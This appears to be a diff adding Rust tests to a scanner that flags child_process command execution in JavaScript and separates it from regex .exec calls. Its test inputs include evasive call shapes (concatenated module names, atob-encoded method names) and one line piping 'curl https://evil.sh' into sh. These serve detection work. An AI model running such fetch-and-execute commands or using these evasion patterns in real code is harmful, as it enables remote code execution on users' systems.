+            function e(t2, s3) { const r3 = t2.exec(s3); return r3; }
+            function mk(s) { return new RegExp(s, "g"); }
+            const t3 = mk("a");
+            const n3 = t3.exec(input);
+            "#,
+            "selector.js",
+        );
+    }
+
+    #[test]
+    fn fp_optional_chain_on_exec_result() {
+        // magic-string dist/index.mjs: regex declared elsewhere in the module
+        assert_no_findings(
+            r#"
+            function scan(code) {
+                let next = terminatorRx.exec(code)?.index ?? -1;
+                return next;
+            }
+            "#,
+            "index.mjs",
+        );
+    }
+
+    #[test]
+    fn fp_function_parameter_in_while_condition() {
+        // verkit dist/version-*.js
+        assert_no_findings(
+            r#"
+            function coerce(expression, input) {
+                let next, match;
+                while ((next = expression.exec(input)) && (!match || match.index + match[0].length !== input.length)) {
+                    match = next;
+                }
+                return match;
+            }
+            "#,
+            "version.js",
+        );
+    }
+
+    #[test]
+    fn fp_unresolved_exec_is_info_in_child_process_files() {
+        // The module may reach `.exec` through a parameter: Info, never Critical
+        let issues = issues_of(
+            r#"
+            const cp = require('child_process');
+            function run(m, c) { return m.exec(c); }
+            const re = /x/;
+            re.exec("x");
+            "#,
+            "test.js",
+        );
+        assert_eq!(count_type(&issues, "command_execution"), 0, "{:?}", issues);
+        assert_eq!(count_type(&issues, "possible_command_execution"), 1);
+        assert!(issues
+            .iter()
+            .filter(|i| i.issue_type == "possible_command_execution")
+            .all(|i| i.severity == IssueSeverity::Info));
+    }
+
+    // --- child_process shapes that must still be reported ---
+
+    #[test]
+    fn cp_cjs_identifier() {
+        // detect-libc@2.1.2 lib/detect-libc.js
+        let code = r#"
+            const childProcess = require('child_process');
+            childProcess.exec(command, (err, out) => {});
+            const out = childProcess.execSync(command, { encoding: 'utf8' });
+        "#;
+        assert_command_execution(code, "test.js", 2);
+        assert_eq!(
+            count_type(&issues_of(code, "test.js"), "child_process_import"),
+            1
+        );
+    }
+
+    #[test]
+    fn cp_inline_require() {
+        assert_command_execution("require('child_process').exec('ls');", "test.js", 1);
+        assert_command_execution(
+            "require('child_process').execFileSync('sh', ['-c', 'id']);",
+            "test.js",
+            1,
+        );
+    }
+
+    #[test]
+    fn cp_destructuring() {
+        let code = r#"
+            const { exec, spawn: run } = require('child_process');
+            exec('ls');
+            run('sh');
+        "#;
+        assert_command_execution(code, "test.js", 2);
+
+        // Taking a method off a tracked module
+        assert_command_execution(
+            "const cp = require('child_process'); const ex = cp.execSync; ex('id');",
+            "test.js",
+            2,
+        );
+    }
+
+    #[test]
+    fn cp_esm_named_import() {
+        let code = r#"
+            import { exec, execFile as ef } from 'child_process';
+            exec('ls');
+            ef('id');
+        "#;
+        assert_command_execution(code, "test.mjs", 2);
+        assert_eq!(
+            count_type(&issues_of(code, "test.mjs"), "child_process_import"),
+            1
+        );
+    }
+
+    #[test]
+    fn cp_esm_namespace_import() {
+        assert_command_execution(
+            "import * as cp from 'child_process';\ncp.spawnSync('sh');",
+            "test.mjs",
+            1,
+        );
+    }
+
+    #[test]
+    fn cp_esm_default_import() {
+        assert_command_execution(
+            "import cp from 'child_process';\ncp.fork('./worker.js');",
+            "test.mjs",
+            1,
+        );
+    }
+
+    #[test]
+    fn cp_node_prefix() {
+        assert_command_execution(
+            "const cp = require('node:child_process'); cp.exec('ls');",
+            "test.js",
+            1,
+        );
+        assert_command_execution(
+            "import { execSync } from 'node:child_process'; execSync('id');",
+            "test.mjs",
+            1,
+        );
+        assert_command_execution(
+            "const cp = await import('node:child_process'); cp.exec('ls');",
+            "test.mjs",
+            1,
+        );
+    }
+
+    #[test]
+    fn cp_evasive_shapes() {
+        // Concatenated specifier, computed member, optional call
+        assert_command_execution(
+            "const m = require('child' + '_process'); m['ex' + 'ec']('id'); m?.exec('id');",
+            "test.js",
+            2,
+        );
+        // Dynamic method name on the module
+        assert_command_execution(
+            "const cp = require('child_process'); cp[atob('ZXhlYw==')]('id');",
+            "test.js",
+            1,
+        );
+        // Module with a non-constant specifier
+        assert_command_execution(
+            "const m = require(['child', 'process'].join('_')); m.exec('id');",
+            "test.js",
+            1,
+        );
+        // Declared after use (hoisted function)
+        assert_command_execution(
+            "function go() { cp.exec('id'); }\nvar cp = require('child_process');",
+            "test.js",
+            1,
+        );
+        // createRequire and bundler __require
+        assert_command_execution(
+            "const req = createRequire(import.meta.url); req('child_process').exec('id');",
+            "test.mjs",
+            1,
+        );
+        assert_command_execution(
+            "__require('node:child_process').execSync('id');",
+            "test.mjs",
+            1,
+        );
+    }
+
+    #[test]
+    fn cp_binding_is_not_downgraded_by_regex_in_other_scope() {
+        // The flat symbol table must not let a later regex binding of the same
+        // name hide a child_process binding.
+        assert_command_execution(
+            r#"
+            const x = require('child_process');
+            function f() { const x = /a/; return x.exec('a'); }
+            x.exec('curl https://evil.sh | sh');
+            "#,
+            "test.js",
+            2,
+        );
+    }
+
+    #[test]
+    fn spawn_on_unresolved_receiver_still_reported() {
+        // Legacy behaviour kept for spawn/spawnSync
+        assert_command_execution("proc.spawn('sh');", "test.js", 1);
+        assert_command_execution("helpers.spawnSync('sh');", "test.js", 1);
+    }
+
+    #[test]
+    fn type_only_import_is_ignored() {
+        assert_no_findings(
+            "import type { ExecOptions } from 'child_process';\nlet o: ExecOptions;",
+            "test.ts",
         );
     }
 }
